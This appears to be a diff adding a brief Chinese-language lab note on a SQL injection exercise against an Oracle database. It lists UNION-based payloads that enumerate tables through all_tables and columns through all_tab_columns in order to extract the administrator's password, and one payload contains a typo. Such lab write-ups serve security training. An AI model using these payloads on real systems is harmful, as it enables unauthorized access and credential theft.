@@ -1,0 +1,10 @@
+# 实验8
+一样的注入点，并且和实验7一样要求我们用administrator登录。
+
+确认列数和回显位的方法不再重复
+
+# 要注意的是，Oracle 不再有 information_schema，但可以通过 all_tables 和 all_tab_columns 两个表得到信息
+# 本题payload：
+  # ' union select NULL,table_name from all_tables--（得到表名，其中有一表名为USERS_BJDJMT）
+  # ' union select NUKLL,column_name from all_tab_columns where table_name='USERS_BJDJMT'--（得到列名，有两列名为PASSWORD_xxx和USERNAME_yyy）
+  # 用普通 union 在 USERS_BJDJMT 中查询这两列，即可得到administrator的口令
